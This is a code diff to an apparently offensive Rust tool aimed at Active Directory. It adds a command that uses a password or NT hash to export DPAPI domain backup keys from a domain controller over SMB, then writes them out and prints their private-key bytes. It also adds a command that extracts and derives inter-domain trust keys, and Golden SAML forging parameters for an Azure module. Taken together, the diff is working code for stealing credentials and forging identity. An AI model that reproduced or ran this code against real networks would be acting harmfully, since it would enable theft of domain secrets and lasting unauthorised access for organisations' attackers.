@@ -4930,7 +4930,7 @@ pub async fn cmd_assess(cli: &Cli, _modules: &[String]) -> i32 {
 // cmd_secrets -- Secrets Dumping
 // ----------------------------------------------
 
-pub async fn cmd_secrets(action: &SecretsAction) -> i32 {
+pub async fn cmd_secrets(cli: &Cli, action: &SecretsAction) -> i32 {
     banner::print_module_banner("SECRETS");
 
     match action {
@@ -5263,6 +5263,166 @@ pub async fn cmd_secrets(action: &SecretsAction) -> i32 {
                     1
                 }
             }
+        }
+        SecretsAction::Backupkeys { target, export_dir } => {
+            use overthrone_core::proto::lsadump::retrieve_remote_backup_keys;
+            use overthrone_core::proto::smb::SmbSession;
+
+            let creds = match crate::require_creds(cli) {
+                Ok(c) => c,
+                Err(code) => return code,
+            };
+            println!(
+                " {} Exporting DPAPI backup keys from {}...",
+                ">".bright_black(),
+                target.cyan()
+            );
+            use crate::auth::AuthData;
+            let smb = match &creds.auth {
+                AuthData::NtlmHash(hash) => {
+                    SmbSession::connect_with_hash(target, &creds.domain, &creds.username, hash)
+                        .await
+                }
+                AuthData::Password(pw) => {
+                    SmbSession::connect(target, &creds.domain, &creds.username, pw).await
+                }
+                AuthData::KerberosTicket(_) => {
+                    banner::print_fail("Backup-key export needs password or NT hash auth");
+                    return 1;
+                }
+            };
+            let smb = match smb {
+                Ok(s) => s,
+                Err(e) => {
+                    banner::print_fail(&format!("SMB connect failed: {e}"));
+                    return 1;
+                }
+            };
+            match retrieve_remote_backup_keys(&smb).await {
+                Ok(keys) if keys.is_empty() => {
+                    banner::print_fail("No DPAPI backup keys returned (need elevated DC access)");
+                    1
+                }
+                Ok(keys) => {
+                    if let Some(dir) = export_dir {
+                        let path = std::path::Path::new(dir);
+                        if let Err(e) = std::fs::create_dir_all(path) {
+                            banner::print_fail(&format!("Cannot create export dir: {e}"));
+                            return 1;
+                        }
+                        for k in &keys {
+                            let stem = k.guid.trim_matches(|c| c == '{' || c == '}');
+                            let pvk_path = path.join(format!("{stem}.pvk"));
+                            let der_path = path.join(format!("{stem}.der"));
+                            if let Err(e) = std::fs::write(&pvk_path, &k.pvk) {
+                                banner::print_fail(&format!(
+                                    "Write failed {}: {e}",
+                                    pvk_path.display()
+                                ));
+                            } else {
+                                overthrone_core::fs_permissions::restrict_file_permissions(
+                                    &pvk_path,
+                                );
+                                banner::print_success(&format!(
+                                    "Wrote PVK: {}",
+                                    pvk_path.display()
+                                ));
+                            }
+                            if !k.cert_der.is_empty() {
+                                if let Err(e) = std::fs::write(&der_path, &k.cert_der) {
+                                    banner::print_fail(&format!(
+                                        "Write failed {}: {e}",
+                                        der_path.display()
+                                    ));
+                                } else {
+                                    banner::print_success(&format!(
+                                        "Wrote cert: {}",
+                                        der_path.display()
+                                    ));
+                                }
+                            }
+                        }
+                    }
+                    for k in &keys {
+                        println!(
+                            " {} {} (v{}, pvk {} bytes, cert {} bytes)",
+                            "[+]".green(),
+                            k.guid.cyan(),
+                            k.version,
+                            k.pvk.len(),
+                            k.cert_der.len()
+                        );
+                        println!("    secret: {}", k.secret_name);
+                        println!("    pvk hex: {}", hex::encode(&k.pvk));
+                    }
+                    banner::print_success(&format!("Exported {} DPAPI backup key(s)", keys.len()));
+                    0
+                }
+                Err(e) => {
+                    banner::print_fail(&format!("Backup-key export failed: {e}"));
+                    1
+                }
+            }
+        }
+        SecretsAction::Trust {
+            clear_password,
+            auth_hex,
+            from_domain,
+            to_domain,
+        } => {
+            use overthrone_core::proto::lsadump::{
+                decode_clear_trust_password, derive_trust_keys, format_trust_keys,
+                parse_trust_auth_entries, trust_keys_from_auth_entry,
+            };
+            let password: Option<String> = if let Some(pw) = clear_password {
+                Some(pw.clone())
+            } else if let Some(hex_blob) = auth_hex {
+                let blob = match hex::decode(hex_blob.trim().trim_start_matches("0x")) {
+                    Ok(b) => b,
+                    Err(e) => {
+                        banner::print_fail(&format!("Invalid --auth-hex: {e}"));
+                        return 1;
+                    }
+                };
+                let mut found = None;
+                for entry in &parse_trust_auth_entries(&blob) {
+                    if let Some(keys) = trust_keys_from_auth_entry(entry, from_domain, to_domain) {
+                        found = Some(keys.password);
+                        break;
+                    }
+                }
+                found
+            } else {
+                None
+            };
+            let pw = match password {
+                Some(p) => p,
+                None => match auth_hex {
+                    Some(hex_blob) => {
+                        let blob = match hex::decode(hex_blob.trim().trim_start_matches("0x")) {
+                            Ok(b) => b,
+                            Err(e) => {
+                                banner::print_fail(&format!("Invalid --auth-hex: {e}"));
+                                return 1;
+                            }
+                        };
+                        match decode_clear_trust_password(&blob) {
+                            Some(p) => p,
+                            None => {
+                                banner::print_fail("No clear-text trust password found in blob");
+                                return 1;
+                            }
+                        }
+                    }
+                    None => {
+                        banner::print_fail("Give --clear-password or --auth-hex");
+                        return 1;
+                    }
+                },
+            };
+            let keys = derive_trust_keys(&pw, from_domain, to_domain);
+            println!("{}", format_trust_keys(&keys));
+            0
         }
     }
 }
@@ -7781,6 +7941,19 @@ pub async fn cmd_azure(cli: &Cli, action: &AzureAction) -> i32 {
     println!(" {} Domain: {}", "\u{2591}".bright_black(), domain.cyan());
     println!(" {} DC: {}", "\u{2591}".bright_black(), dc_ip.cyan());
 
+    let (golden_saml_cert, golden_saml_key, golden_saml_issuer) = match action {
+        AzureAction::GoldenSaml {
+            signing_cert,
+            signing_key,
+            idp_entity_id,
+        } => (
+            signing_cert.clone(),
+            signing_key.clone(),
+            idp_entity_id.clone(),
+        ),
+        _ => (None, None, None),
+    };
+
     let operation = match action {
         AzureAction::Enum => overthrone_core::azure_ad::AzureAdOperation::EnumHybridIdentity,
         AzureAction::SeamlessSso => overthrone_core::azure_ad::AzureAdOperation::SeamlessSsoAbuse,
@@ -7821,6 +7994,9 @@ pub async fn cmd_azure(cli: &Cli, action: &AzureAction) -> i32 {
         nt_hash: cli.nt_hash.clone(),
         enumerate_hybrid: matches!(action, AzureAction::Enum),
         operation,
+        golden_saml_cert,
+        golden_saml_key,
+        golden_saml_issuer,
     };
 
     match ldap_result {
